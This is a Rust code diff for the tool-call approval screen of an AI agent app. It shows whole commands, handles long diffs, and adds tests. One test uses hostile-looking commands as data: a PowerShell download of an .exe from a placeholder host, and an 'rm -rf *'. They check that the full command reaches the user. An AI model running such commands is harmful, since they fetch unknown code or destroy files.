@@ -172,7 +172,11 @@ impl Docks {
                 // The file, and in the box what changes in it.
                 ui.add(what);
                 ui.add_space(6.0);
-                boxed(ui, (&w.id, "detail"), |ui| diff_lines(ui, &w.detail));
+                boxed(ui, (&w.id, "detail"), |ui| diff_lines(ui, Id::unique(("diff-heights", &w.id)), &w.detail));
+                if let Some(long) = how_long(&w.detail) {
+                    ui.add_space(6.0);
+                    ui.add(egui::Label::new(RichText::new(long).size(12.0).color(p.muted_fg)).wrap());
+                }
             }
             if !folder.is_empty() {
                 ui.add_space(6.0);
@@ -425,12 +429,10 @@ fn describe(w: &Waiting, t: &Tr) -> (Icon, String, String, String) {
     let s = w.summary.as_str();
     match w.tool.as_str() {
         "exec" => {
-            // "command\n(folder)"
-            let (cmd, dir) = match s.rsplit_once("\n(").and_then(|(c, d)| Some((c, d.strip_suffix(')')?))) {
-                Some((c, d)) if !d.contains('\n') => (c, d),
-                _ => (s, ""),
-            };
-            (Icon::TERMINAL, t.approval_title_exec.into(), cmd.into(), dir.into())
+            // "command\n(folder)", but only when the call names a folder: a command
+            // may end in brackets itself, and all of it has to stand in the box.
+            let cmd = if w.folder.is_empty() { s } else { s.strip_suffix(&format!("\n({})", w.folder)).unwrap_or(s) };
+            (Icon::TERMINAL, t.approval_title_exec.into(), cmd.into(), w.folder.clone())
         }
         "write_file" | "edit_file" | "apply_patch" => {
             let paths = ["Write ", "Edit ", "Patch "].iter().find_map(|v| s.strip_prefix(v)).unwrap_or(s);
@@ -490,21 +492,63 @@ fn boxed(ui: &mut egui::Ui, id: impl egui::AsIdSalt, add: impl FnOnce(&mut egui:
     });
 }
 
-/// A diff with wrapped lines, so that nothing is hidden at the right edge.
-fn diff_lines(ui: &mut egui::Ui, diff: &str) {
-    let p = style::palette(ui);
-    for line in diff.lines() {
-        let (fg, bg) = match line.chars().next() {
-            Some('+') => (p.ok, p.ok.gamma_multiply(0.12)),
-            Some('-') => (p.danger, p.danger.gamma_multiply(0.12)),
-            Some('@' | '*') => (p.fg, Color32::TRANSPARENT),
-            _ => (p.muted_fg, Color32::TRANSPARENT),
-        };
-        egui::Frame::new().fill(bg).inner_margin(Margin::symmetric(4, 0)).show(ui, |ui| {
-            ui.set_width(ui.available_width());
-            ui.add(egui::Label::new(RichText::new(line).monospace().size(12.0).color(fg)).wrap());
-        });
+/// A change of more lines says how many there are, and is drawn only where it is
+/// in view.
+const MANY: usize = 400;
+
+/// What stands under a long change: how much there is to read, and whether the core
+/// has left something out (it says so in a line of its own, see `approval::detail`).
+fn how_long(diff: &str) -> Option<String> {
+    let n = diff.lines().count();
+    // (A few long lines are cut as well: a page with a picture in it.)
+    if let Some(left_out) = diff.lines().find(|l| l.starts_with("… (") && l.ends_with(") …")) {
+        let n = n - 1;
+        return Some(punibot_core::say!("This is not all. {n} lines are here, scroll inside the box to see them; between them: {left_out}", "Chưa phải tất cả. Ở đây có {n} dòng, cuộn trong khung để xem; ở giữa: {left_out}"));
     }
+    (n > MANY).then(|| punibot_core::say!("{n} lines, scroll inside the box to see them all", "{n} dòng, cuộn trong khung để xem hết"))
+}
+
+/// A diff with wrapped lines, so that nothing is hidden at the right edge. `id` is
+/// where it keeps how high the lines of a long one are.
+fn diff_lines(ui: &mut egui::Ui, id: Id, diff: &str) {
+    let lines: Vec<&str> = diff.lines().collect();
+    if lines.len() <= MANY {
+        lines.iter().for_each(|line| diff_line(ui, line));
+        return;
+    }
+    // As high as each was when it was drawn last. One nobody has seen yet counts as one row.
+    let row = ui.ctx().fonts_mut(|f| f.row_height(&FontId::monospace(12.0)));
+    let mut heights: Vec<f32> = ui.data_mut(|d| d.get_temp(id)).unwrap_or_default();
+    heights.resize(lines.len(), row);
+    let view = ui.clip_rect();
+    // (Other lines come to the place of these when it is scrolled.)
+    ui.ctx().allow_widget_id_changes_in(view.expand(200.0));
+    let mut skipped = 0.0;
+    for (i, (line, height)) in lines.iter().zip(&mut heights).enumerate() {
+        let top = ui.cursor().top() + skipped;
+        if top >= view.bottom() || top + *height <= view.top() {
+            skipped += *height;
+            continue;
+        }
+        ui.add_space(std::mem::take(&mut skipped));
+        *height = ui.push_id(i, |ui| diff_line(ui, line)).response.rect.height();
+    }
+    ui.add_space(skipped);
+    ui.data_mut(|d| d.insert_temp(id, heights));
+}
+
+fn diff_line(ui: &mut egui::Ui, line: &str) {
+    let p = style::palette(ui);
+    let (fg, bg) = match line.chars().next() {
+        Some('+') => (p.ok, p.ok.gamma_multiply(0.12)),
+        Some('-') => (p.danger, p.danger.gamma_multiply(0.12)),
+        Some('@' | '*') => (p.fg, Color32::TRANSPARENT),
+        _ => (p.muted_fg, Color32::TRANSPARENT),
+    };
+    egui::Frame::new().fill(bg).inner_margin(Margin::symmetric(4, 0)).show(ui, |ui| {
+        ui.set_width(ui.available_width());
+        ui.add(egui::Label::new(RichText::new(line).monospace().size(12.0).color(fg)).wrap());
+    });
 }
 
 /// One option: a round or square mark, the label, what it means below.
@@ -594,6 +638,10 @@ pub fn demo(rt: &punibot_core::runtime::Runtime, state: &std::sync::Arc<punibot_
                     let (old, new) = ("fn greet(name: &str) -> String {\n    format!(\"Hello {name}\")\n}", "fn greet(name: &str) -> String {\n    if name.is_empty() {\n        return \"Xin chào\".into();\n    }\n    format!(\"Xin chào {name}\")\n}");
                     ask("edit_file", json!({ "path": r"crates\punibot-app\src\greeting.rs", "old_text": old, "new_text": new }), "", &[approval::FILES]).await
                 }
+                "big" => {
+                    let text: String = (1..=7_000).map(|i| format!("dòng {i} của một tệp dài {}\n", "rất ".repeat(i % 40))).collect();
+                    ask("write_file", json!({ "path": r"docs\dai.txt", "content": text }), "", &[approval::FILES]).await
+                }
                 "mcp" => ask("call_tool", json!({ "name": "mcp_github_create_issue", "arguments": { "repo": "puni", "title": "Nút Gửi bị lệch" } }), "", &["mcp_github_create_issue"]).await,
                 "question" | "questions" | "multi" => {
                     let db = json!({ "header": "Lưu trữ", "question": "Ghi chú nên được lưu ở đâu?", "options": [
@@ -652,15 +700,89 @@ mod tests {
     #[test]
     fn a_call_is_described_in_the_users_language() {
         let t = &Tr::EN;
-        let (_, title, text, dir) = describe(&waiting("exec", "cargo test\n(C:\\a b)"), t);
+        let (_, title, text, dir) = describe(&Waiting { folder: "C:\\a b".into(), ..waiting("exec", "cargo test\n(C:\\a b)") }, t);
         assert_eq!((title.as_str(), text.as_str(), dir.as_str()), (t.approval_title_exec, "cargo test", "C:\\a b"));
-        // A last line in brackets that belongs to the command stays with it when more follows.
-        let (_, _, text, dir) = describe(&waiting("exec", "foo\n(bar\nbaz)"), t);
-        assert_eq!((text.as_str(), dir.as_str()), ("foo\n(bar\nbaz)", ""));
         assert_eq!(describe(&waiting("apply_patch", "Patch a.rs, b.rs"), t).2, "a.rs, b.rs");
         let (_, title, text, _) = describe(&waiting("coding_agent", "Hand to codex: fix: the bug"), t);
         assert!(title.contains("codex") && text == "fix: the bug");
-        assert_eq!(describe(&waiting("call_tool", "MCP tool mcp_x {}"), t).2, "mcp_x {}");
+        assert_eq!(describe(&waiting("call_tool", "MCP tool mcp_x\nto: me"), t).2, "mcp_x\nto: me");
+    }
+
+    /// A last line in brackets is a part of the command like any other.
+    #[test]
+    fn all_of_a_command_stands_in_the_box() {
+        let card = |args: serde_json::Value| {
+            let folder = args["working_dir"].as_str().unwrap_or("").to_string();
+            let (_, _, text, dir) = describe(&Waiting { folder, ..waiting("exec", &approval::summary("exec", &args)) }, &Tr::EN);
+            (text, dir)
+        };
+        for command in ["npm ci\n(cd web && npm run build)", "$out = 'x.exe'\n(New-Object Net.WebClient).DownloadFile('https://a.example/y.exe', $out)", "npm run build\n(cd dist && rm -rf *)", "foo\n(bar\nbaz)", "(cd web && npm ci)", "cargo test"] {
+            assert_eq!(card(serde_json::json!({ "command": command })), (command.to_string(), String::new()));
+            // With a folder, too, also when the command seems to name another one.
+            for dir in ["C:\\a b", "cd dist && rm -rf *"] {
+                assert_eq!(card(serde_json::json!({ "command": command, "working_dir": dir })), (command.to_string(), dir.to_string()));
+            }
+        }
+    }
+
+    #[test]
+    fn a_long_change_says_how_long_it_is() {
+        let written = |n: usize| approval::detail("write_file", &serde_json::json!({ "path": "a.txt", "content": "x\n".repeat(n) }));
+        assert_eq!(how_long(&written(MANY)), None);
+        assert!(how_long(&written(1_234)).unwrap().starts_with("1234 "));
+        // Longer than a card can be: what is here, and what is not.
+        let long = how_long(&written(6_000)).unwrap();
+        assert!(long.contains("4999") && long.contains("1001"), "{long}");
+        // The same for few lines, when they are long.
+        let write = |text: String| approval::detail("write_file", &serde_json::json!({ "path": "a.html", "content": text }));
+        let cut = write("x".repeat(400_000));
+        let note = cut.lines().find(|l| l.starts_with("… (")).unwrap();
+        assert!(cut.lines().count() < MANY && how_long(&cut).unwrap().ends_with(note), "{note}");
+        // All of it is here, whatever the file itself says.
+        assert_eq!(how_long(&write(format!("{}\n… (xem tiếp) …\n", "x".repeat(100_000)))), None);
+    }
+
+    /// Every line of a long change can be scrolled to, and only those in view are drawn.
+    #[test]
+    fn a_long_change_is_drawn_where_it_is_looked_at() {
+        fn words(shape: &egui::Shape, out: &mut Vec<String>) {
+            match shape {
+                egui::Shape::Vec(all) => all.iter().for_each(|s| words(s, out)),
+                egui::Shape::Text(t) => out.push(t.galley.text().to_string()),
+                _ => {}
+            }
+        }
+        let ctx = egui::Context::default();
+        crate::fonts::install(&ctx);
+        style::install(&ctx);
+        // (Some of them take several rows.)
+        let lines: Vec<String> = (0..600).map(|i| format!("+{i}{}", " chữ".repeat(if i % 9 == 0 { 60 } else { 1 }))).collect();
+        let diff = lines.join("\n");
+        let frame = |offset: f32| -> (Vec<String>, f32) {
+            let screen = egui::Rect::from_min_size(egui::Pos2::ZERO, egui::vec2(500.0, 400.0));
+            let input = egui::RawInput { screen_rect: Some(screen), ..Default::default() };
+            let mut high = 0.0;
+            let mut drawn = ctx.run_ui(input, |ui| {
+                ui.spacing_mut().item_spacing.y = 0.0;
+                let area = egui::ScrollArea::vertical().max_height(138.0).auto_shrink([false, true]).vertical_scroll_offset(offset);
+                high = area.show(ui, |ui| diff_lines(ui, Id::unique("test"), &diff)).content_size.y;
+            });
+            drawn.textures_delta.clear();
+            let mut said = Vec::new();
+            drawn.shapes.iter().for_each(|s| words(&s.shape, &mut said));
+            (said, high)
+        };
+        let mut seen = std::collections::HashSet::new();
+        let (mut offset, mut high) = (0.0, f32::MAX);
+        while offset < high {
+            let (said, now) = frame(offset);
+            assert!(said.len() < 20, "{} lines at {offset}", said.len());
+            seen.extend(said);
+            (offset, high) = (offset + 100.0, now);
+        }
+        assert!(lines.iter().all(|l| seen.contains(l)), "{} of {}", seen.len(), lines.len());
+        // The long ones have made it higher than one row each.
+        assert!(high > 600.0 * 12.0 * 1.3, "{high}");
     }
 
     #[test]
